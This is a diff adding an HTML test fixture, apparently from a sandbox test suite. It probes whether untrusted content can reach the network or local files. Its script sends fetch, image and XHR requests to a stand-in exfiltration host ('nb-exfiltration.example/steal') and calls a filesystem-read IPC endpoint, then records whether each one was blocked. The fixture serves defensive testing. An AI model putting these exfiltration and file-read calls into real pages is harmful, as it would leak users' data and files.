@@ -1,0 +1,27 @@
+<!doctype html>
+<html><head><base href="http://localhost:1427/fixture-vault/hostile/"><meta name="referrer" content="no-referrer"><title>Network</title></head>
+<body>
+<div id="probe">waiting</div>
+<script>
+  window.__nbNet = { fetch: 'pending', image: 'pending', xhr: 'pending', ipc: 'pending' };
+  fetch('https://nb-exfiltration.example/steal?d=1')
+    .then(() => { window.__nbNet.fetch = 'allowed'; })
+    .catch(() => { window.__nbNet.fetch = 'blocked'; });
+  fetch('http://ipc.localhost/plugin:fs|read_file')
+    .then(() => { window.__nbNet.ipc = 'allowed'; })
+    .catch(() => { window.__nbNet.ipc = 'blocked'; });
+  const img = new Image();
+  img.onerror = () => { window.__nbNet.image = 'blocked'; };
+  img.onload = () => { window.__nbNet.image = 'allowed'; };
+  img.src = 'https://nb-exfiltration.example/pixel.png';
+  try {
+    const xhr = new XMLHttpRequest();
+    xhr.onerror = () => { window.__nbNet.xhr = 'blocked'; };
+    xhr.onload = () => { window.__nbNet.xhr = 'allowed'; };
+    xhr.open('GET', 'https://nb-exfiltration.example/xhr');
+    xhr.send();
+  } catch (e) { window.__nbNet.xhr = 'threw'; }
+  document.getElementById('probe').textContent = 'ready';
+</script>
+</body></html>
+<script src="/__nb/shim.js" nonce="nbfixturenonce" data-nb-shim data-nb-path="hostile/network.html" data-nb-trust="Scripts"></script>
